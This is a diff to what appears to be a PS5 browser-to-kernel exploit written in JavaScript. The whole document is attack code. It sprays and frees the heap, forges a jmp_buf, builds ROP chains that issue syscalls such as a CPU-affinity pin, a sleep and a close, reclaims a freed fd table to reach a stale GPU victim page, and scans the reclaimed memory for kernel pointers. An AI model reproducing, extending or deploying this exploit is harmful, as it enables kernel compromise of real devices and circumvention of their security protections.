@@ -675,7 +675,6 @@ async function boot_native_stage(handoff) {
       __perf_counters.probePres++;
       checkpoint_write(name, 'pre');
       beacon('PROBE-PRE', name);
-      flush_beacons();
     };
     // Phase milestones for the [time] report (only recorded, nothing is logged
     // mid-run so the heap stays untouched).
@@ -707,7 +706,6 @@ async function boot_native_stage(handoff) {
       if (PROBE_MILESTONES[name]) mark_time(PROBE_MILESTONES[name]);
       checkpoint_write(name, 'post', extra);
       beacon('PROBE-POST', extra ? name + '|' + extra : name);
-      flush_beacons();
     };
 
     // Step 1: capture a real FreeBSD jmp_buf via the one-argument K1 wrapper.
@@ -728,6 +726,17 @@ async function boot_native_stage(handoff) {
     beacon('SJ-POST', `rip=0x${hex64(sjRip)}|rsp=0x${hex64(sjRsp)}|cw=0x${hex32(stage_view.getUint16(JMPBUF_ORIG + 0x40, true))}|mx=0x${hex32(stage_view.getUint16(JMPBUF_ORIG + 0x44, true))}`);
     flush_beacons();
     if (!(sjRip >= module && sjRip < module + TEXT_END) || !sjRsp) throw new Error('SETJMP_CAPTURE');
+
+    // Drop FontRanges spray/keep (~100+ MB) before kernel stage to avoid WebContent OOM.
+    try {
+      const releasedSprays = fr_spray.length;
+      for (let i = 0; i < fr_spray.length; i++) fr_spray[i].length = 0;
+      fr_spray.length = 0;
+      for (let i = 0; i < fr_keep.length; i++) fr_keep[i].length = 0;
+      fr_keep.length = 0;
+      beacon('FR-RELEASE', `sprays=${releasedSprays}`);
+      flush_beacons();
+    } catch (ignore_release) {}
     mark_time('native: setjmp captured, ROP chain start');
 
     // Minimal SROP-only path: skip early diagnostic triggers to avoid the
@@ -2614,6 +2623,18 @@ return;
       return;
     }
 
+    // Pin WebContent thread to allowed CPU 9 (16-byte cpuset mask on PS5)
+    // so shm frees and fd-table allocation stay on the same per-CPU page queues.
+    for (let i = 0; i < 16; i += 8) stage_write64(stage_view, p12_map_off + 0x800 + i, i === 0 ? 512n : 0n);
+    p12_frame(488, 3, 1, 0xffffffffffffffffn, 16, stage.backing + p12_map_off + 0x800, 0);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+    probePreWait('p12fd-cpupin');
+    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12fdPinL = stage_view.getUint32(RESULT_OFF, true), p12fdPinH = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12fd-cpupin', `res=0x${hex32(p12fdPinH)}${hex32(p12fdPinL)}`);
+
     // ==== Session 100: fd-table reclaim of stale GPU victim via 2048-entry grow ====
     const P12FD_CHAIN = p12_map_off + 0x4000;
     if (P12FD_CHAIN + 0x4f00 > 0x20000) { verdict('P12FD_CHAIN_SPACE_FAIL', 'fail'); return; }
@@ -2662,7 +2683,9 @@ return;
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdG3L = stage_view.getUint32(RESULT_OFF, true), p12fdG3H = stage_view.getUint32(RESULT_OFF + 4, true);
-    // Free all 48 victim pages, then one dup allocates the active 4096-entry table immediately.
+    // Free all 48 victim pages, settle deferred frees for 25 ms, then dup allocates the 4096-entry table.
+    stage_write64(stage_view, p12_ts_off, 0);
+    stage_write64(stage_view, p12_ts_off + 8, 25000000);
     p12fdPos = P12FD_CHAIN;
     p12fdPush(targets.pop_rax); p12fdPush(480);
     p12fdPush(targets.pop_rdi); p12fdPush(p12v_fd);
@@ -2670,6 +2693,10 @@ return;
     p12fdPush(trampoline);
     p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x20);
     p12fdPush(targets.store_rax);
+    p12fdPush(targets.pop_rax); p12fdPush(240);
+    p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + p12_ts_off);
+    p12fdPush(targets.pop_rsi); p12fdPush(0);
+    p12fdPush(trampoline);
     p12fdPush(targets.pop_rax); p12fdPush(41);
     p12fdPush(targets.pop_rdi); p12fdPush(p12_shm_fd);
     p12fdPush(trampoline);
@@ -2689,24 +2716,28 @@ return;
     const p12fdLastBL = stage_view.getUint32(RESULT_OFF, true), p12fdLastBH = stage_view.getUint32(RESULT_OFF + 4, true);
     probePost('p12fd-free-reclaim', `g1=0x${hex32(p12fdG1H)}${hex32(p12fdG1L)}|g2=0x${hex32(p12fdG2H)}${hex32(p12fdG2L)}|g3=0x${hex32(p12fdG3H)}${hex32(p12fdG3L)}|ftB=0x${hex32(p12fdFtBH)}${hex32(p12fdFtBL)}|lastB=0x${hex32(p12fdLastBH)}${hex32(p12fdLastBL)}|clB=0x${hex32(p12fdClH)}${hex32(p12fdClL)}`);
 
-    const P12FD_PAY0 = 0x20007ffffffffffn;
-    const P12FD_PAY1 = 0x4000000001fffffn;
+    const P12FD_PAY0_LO = 0xffffffff, P12FD_PAY0_HI = 0x020007ff;
+    const P12FD_PAY1_LO = 0x001fffff, P12FD_PAY1_HI = 0x04000000;
     const p12fdScan = () => {
       let nz = 0, ptrs = 0, pays = 0, sample = '';
       let sampleOff = -1, sampleQ0 = 0n;
       for (let off = 0; off + 0x18 <= 0x1000; off += 8) {
-        const q0 = p12fdU64(p12_dst_off + off);
-        const q8 = p12fdU64(p12_dst_off + off + 8);
-        const q10 = p12fdU64(p12_dst_off + off + 0x10);
-        if (q0 !== 0n || q8 !== 0n || q10 !== 0n) nz++;
-        if (q8 === P12FD_PAY0 && q10 === P12FD_PAY1) {
+        const q0lo = stage_view.getUint32(p12_dst_off + off, true);
+        const q0hi = stage_view.getUint32(p12_dst_off + off + 4, true);
+        const q8lo = stage_view.getUint32(p12_dst_off + off + 8, true);
+        const q8hi = stage_view.getUint32(p12_dst_off + off + 12, true);
+        const q10lo = stage_view.getUint32(p12_dst_off + off + 0x10, true);
+        const q10hi = stage_view.getUint32(p12_dst_off + off + 0x14, true);
+        if (q0lo !== 0 || q0hi !== 0 || q8lo !== 0 || q8hi !== 0 || q10lo !== 0 || q10hi !== 0) nz++;
+        if (q8lo === P12FD_PAY0_LO && q8hi === P12FD_PAY0_HI && q10lo === P12FD_PAY1_LO && q10hi === P12FD_PAY1_HI) {
           pays++;
           if (!sample) {
+            const q0 = BigInt(q0lo) | (BigInt(q0hi) << 32n);
             sample = '0x' + q0.toString(16) + '@0x' + off.toString(16);
             sampleOff = off; sampleQ0 = q0;
           }
         }
-        if (q0 >= 0xffff800000000000n && q0 < 0xffffffffffffffffn) ptrs++;
+        if (q0hi >= 0xffff8000 && !(q0hi === 0xffffffff && q0lo === 0xffffffff)) ptrs++;
       }
       const qoff0 = p12fdU64(p12_dst_off);
       const qoff8 = p12fdU64(p12_dst_off + 8);
